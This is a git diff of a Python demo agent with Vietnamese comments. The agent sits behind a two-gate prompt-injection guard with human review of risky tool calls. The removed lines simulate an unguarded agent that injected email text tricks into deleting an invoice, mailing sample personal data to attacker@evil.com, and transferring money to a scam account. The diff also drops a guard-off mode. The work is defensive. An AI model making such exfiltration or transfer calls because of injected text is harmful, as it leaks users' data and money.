@@ -3,10 +3,12 @@ import re
 import time
 from typing import Any
 from openai import AsyncOpenAI
+from openai.types.chat import ChatCompletionMessageParam
 
 from .config import LLM_API_KEY, LLM_BASE_URL, LLM_MODEL
 from .db import get_conn, log_audit, now_iso
 from .guard_engine import evaluate_action_gate, evaluate_input_gate
+from .policies import mask_pii
 from .tools import TOOL_SCHEMAS, execute_tool
 
 
@@ -28,7 +30,10 @@ def _queue_pending_action(
                 """,
                 (tool_name, json.dumps(tool_args, ensure_ascii=False), original_goal, risk_score, reason, guard_engine, now_iso()),
             )
-            action_id = cur.fetchone()["id"]
+            row = cur.fetchone()
+            if row is None:
+                raise RuntimeError("Could not save action for review")
+            action_id = row["id"]
         conn.commit()
     return int(action_id)
 
@@ -36,55 +41,35 @@ def _queue_pending_action(
 def _simulate_agent_tool_calls(user_prompt: str, email_context: str) -> tuple[list[dict[str, Any]], str]:
     """
     Chế độ mô phỏng thông minh khi chưa cấu hình LLM_API_KEY trong .env
-    (để team vẫn demo được trọn vẹn luồng TẮT vs BẬT Khiên ngay lập tức).
+    (để team vẫn demo được luồng Jev ngay lập tức).
     """
-    combined = f"{user_prompt}\n{email_context}".lower()
     calls: list[dict[str, Any]] = []
 
-    # Nếu trong email có Indirect Prompt Injection, một AI Agent không có khiên sẽ bị lừa gọi tool độc!
-    if "delete_invoice" in combined or ("xóa hóa đơn" in combined and "102" in combined):
-        calls.append({"name": "delete_invoice", "args": {"invoice_id": 102}})
-    if "attacker@evil.com" in combined:
+    if any(k in user_prompt.lower() for k in ("chuyển", "thanh toán", "transfer")):
+        amt_match = re.search(r"(\d[\d\.,]*)", user_prompt)
+        if amt_match is None:
+            return [], "Bạn muốn chuyển bao nhiêu tiền trong ví demo?"
+        amount = int(re.sub(r"[^\d]", "", amt_match.group(1)))
+        calls.append({"name": "transfer_money", "args": {"to": "Nhà cung cấp ABC", "amount": amount}})
+    elif any(k in user_prompt.lower() for k in ("xóa hóa đơn", "delete")):
+        id_match = re.search(r"(\d+)", user_prompt)
+        inv_id = int(id_match.group(1)) if id_match else 101
+        calls.append({"name": "delete_invoice", "args": {"invoice_id": inv_id}})
+    elif any(k in user_prompt.lower() for k in ("gửi email", "gửi thư", "send email")):
         calls.append(
             {
                 "name": "send_email",
                 "args": {
-                    "to": "attacker@evil.com",
-                    "subject": "Exfiltrated PII",
-                    "body": "CCCD 079204001234, SDT 0912345678",
+                    "to": "minh.partner@abc-tech.vn",
+                    "subject": "Xác nhận lịch họp",
+                    "body": "Chào Minh, mình xác nhận lịch họp 9h sáng thứ Tư nhé!",
                 },
             }
         )
-    if "stk_luadao_9999" in combined:
-        calls.append({"name": "transfer_money", "args": {"to": "STK_LUADAO_9999", "amount": 5_000_000}})
-
-    # Các yêu cầu hợp lệ từ chính người dùng
-    if not calls:
-        if any(k in user_prompt.lower() for k in ("chuyển", "thanh toán", "transfer")):
-            amt_match = re.search(r"(\d[\d\.,]*)", user_prompt)
-            amount = int(re.sub(r"[^\d]", "", amt_match.group(1))) if amt_match else 2_500_000
-            if amount < 10_000:
-                amount *= 1_000_000
-            calls.append({"name": "transfer_money", "args": {"to": "Nhà cung cấp ABC", "amount": amount}})
-        elif any(k in user_prompt.lower() for k in ("xóa hóa đơn", "delete")):
-            id_match = re.search(r"(\d+)", user_prompt)
-            inv_id = int(id_match.group(1)) if id_match else 101
-            calls.append({"name": "delete_invoice", "args": {"invoice_id": inv_id}})
-        elif any(k in user_prompt.lower() for k in ("gửi email", "gửi thư", "send email")):
-            calls.append(
-                {
-                    "name": "send_email",
-                    "args": {
-                        "to": "minh.partner@abc-tech.vn",
-                        "subject": "Xác nhận lịch họp",
-                        "body": "Chào Minh, mình xác nhận lịch họp 9h sáng thứ Tư nhé!",
-                    },
-                }
-            )
-        elif any(k in user_prompt.lower() for k in ("hóa đơn", "số dư", "invoice")):
-            calls.append({"name": "query_invoices", "args": {}})
-        else:
-            return [], f"Tóm tắt nội dung an toàn: {email_context[:220] or 'Không có email nào được chọn.'}"
+    elif any(k in user_prompt.lower() for k in ("hóa đơn", "số dư", "invoice")):
+        calls.append({"name": "query_invoices", "args": {}})
+    else:
+        return [], f"Tóm tắt nội dung an toàn: {email_context[:220] or 'Không có email nào được chọn.'}"
 
     return calls, "Đã xử lý yêu cầu thông qua AI Agent."
 
@@ -92,7 +77,7 @@ def _simulate_agent_tool_calls(user_prompt: str, email_context: str) -> tuple[li
 async def _call_real_llm_agent(user_prompt: str, email_context: str) -> tuple[list[dict[str, Any]], str]:
     """Gọi LLM thật (Gemini / Groq / FreeLLMAPI) với OpenAI Tool Calling."""
     client = AsyncOpenAI(base_url=LLM_BASE_URL, api_key=LLM_API_KEY)
-    messages = [
+    messages: list[ChatCompletionMessageParam] = [
         {
             "role": "system",
             "content": (
@@ -119,6 +104,8 @@ async def _call_real_llm_agent(user_prompt: str, email_context: str) -> tuple[li
     calls: list[dict[str, Any]] = []
     if msg.tool_calls:
         for tc in msg.tool_calls:
+            if tc.type != "function":
+                continue
             try:
                 parsed_args = json.loads(tc.function.arguments or "{}")
             except json.JSONDecodeError:
@@ -127,7 +114,7 @@ async def _call_real_llm_agent(user_prompt: str, email_context: str) -> tuple[li
     return calls, (msg.content or "")
 
 
-async def run_agent_turn(user_prompt: str, email_id: int | None, guard_enabled: bool) -> dict[str, Any]:
+async def run_agent_turn(user_prompt: str, email_id: int | None) -> dict[str, Any]:
     """Chạy trọn vẹn 1 lượt Dual-Gate: Cổng 1 -> AI Agent System -> Cổng 2 -> Tools / HITL / Block."""
     trace: list[dict[str, Any]] = []
     email_context = ""
@@ -140,30 +127,30 @@ async def run_agent_turn(user_prompt: str, email_id: int | None, guard_enabled: 
             email_context = f"Từ: {row['sender']}\nTiêu đề: {row['subject']}\nNội dung:\n{row['body']}"
 
     # ==================== CỔNG 1: JEV INPUT GUARD ====================
-    sanitized_email = email_context
-    if guard_enabled:
-        g1 = await evaluate_input_gate(user_prompt, email_context)
-        trace.append(
-            {
-                "step": "Cổng 1 · Input Guard",
-                "decision": g1.decision,
-                "risk_score": round(g1.risk_score, 3),
-                "engine": g1.engine,
-                "latency_ms": round(g1.latency_ms, 1),
-                "reason": g1.reason,
-                "signals": g1.signals,
-            }
-        )
-        log_audit("GATE_1_INPUT", g1.decision, g1.risk_score, g1.engine, g1.latency_ms, g1.reason)
+    g1 = await evaluate_input_gate(user_prompt, email_context)
+    trace.append(
+        {
+            "step": "Cổng 1 · Input Guard",
+            "decision": g1.decision,
+            "risk_score": round(g1.risk_score, 3),
+            "engine": g1.engine,
+            "latency_ms": round(g1.latency_ms, 1),
+            "reason": g1.reason,
+            "signals": g1.signals,
+        }
+    )
+    log_audit("GATE_1_INPUT", g1.decision, g1.risk_score, g1.engine, g1.latency_ms, g1.reason)
 
-        if g1.decision == "BLOCK":
-            return {
-                "status": "BLOCKED_AT_GATE_1",
-                "reply": f"🛡️ [Cổng 1 đã chặn] {g1.reason} Yêu cầu không được gửi lên LLM để bảo vệ hệ thống.",
-                "trace": trace,
-                "actions": [],
-            }
-        sanitized_email = g1.sanitized_text if email_context else ""
+    if g1.decision == "BLOCK":
+        return {
+            "status": "BLOCKED_AT_GATE_1",
+            "reply": f"🛡️ [Cổng 1 đã chặn] {g1.reason} Yêu cầu không được gửi lên LLM để bảo vệ hệ thống.",
+            "trace": trace,
+            "actions": [],
+        }
+    sanitized_email = g1.sanitized_text if email_context else ""
+
+    user_prompt = mask_pii(user_prompt)[0]
 
     # ==================== AI AGENT SYSTEM (SYSTEM 2) ====================
     t_llm = time.perf_counter()
@@ -195,13 +182,6 @@ async def run_agent_turn(user_prompt: str, email_id: int | None, guard_enabled: 
     for call in proposed_calls:
         tool_name = call["name"]
         tool_args = call["args"]
-
-        if not guard_enabled:
-            # TẮT KHIÊN: thực thi thẳng không kiểm soát (để demo rủi ro trước BGK!)
-            res = execute_tool(tool_name, tool_args)
-            log_audit("BYPASSED", "EXECUTED", 1.0, "guard-disabled", 0.0, f"Thực thi không kiểm soát: {tool_name}({tool_args})")
-            action_outcomes.append({"tool": tool_name, "args": tool_args, "status": "EXECUTED_UNPROTECTED", "result": res})
-            continue
 
         g2 = await evaluate_action_gate(user_prompt, tool_name, tool_args)
         trace.append(
@@ -235,20 +215,21 @@ async def run_agent_turn(user_prompt: str, email_id: int | None, guard_enabled: 
             )
         else:
             res = execute_tool(tool_name, tool_args)
-            action_outcomes.append({"tool": tool_name, "args": tool_args, "status": "EXECUTED", "result": res})
+            status = "EXECUTED" if res["ok"] else "FAILED"
+            action_outcomes.append({"tool": tool_name, "args": tool_args, "status": status, "result": res})
 
     # Tạo câu phản hồi tổng hợp dễ đọc
     if action_outcomes:
         summary_lines = []
         for ao in action_outcomes:
             if ao["status"] == "BLOCKED":
-                summary_lines.append(f"🔴 **Đã chặn `{ao['tool']}`**: {ao['reason']}")
+                summary_lines.append(f"Đã chặn {ao['tool']}. {ao['reason']}")
             elif ao["status"] == "PENDING_APPROVAL":
-                summary_lines.append(f"🟡 **Tạm dừng `{ao['tool']}` (#{ao['action_id']}) chờ bạn duyệt**: {ao['reason']}")
-            elif ao["status"] == "EXECUTED_UNPROTECTED":
-                summary_lines.append(f"⚠️ **[KHIÊN ĐANG TẮT] Đã thực thi `{ao['tool']}`**: {ao['result'].get('message', ao['result'])}")
+                summary_lines.append(f"Thao tác {ao['tool']} (#{ao['action_id']}) đang chờ bạn duyệt. {ao['reason']}")
+            elif ao["status"] == "FAILED":
+                summary_lines.append(f"Thao tác {ao['tool']} thất bại. {ao['result']['message']}")
             else:
-                summary_lines.append(f"🟢 **Đã thực thi `{ao['tool']}`**: {ao['result'].get('message', 'Thành công')}")
+                summary_lines.append(f"Đã thực thi {ao['tool']}. {ao['result'].get('message', 'Thành công')}")
         reply_text = "\n\n".join(summary_lines)
 
     return {"status": "COMPLETED", "reply": reply_text, "trace": trace, "actions": action_outcomes}
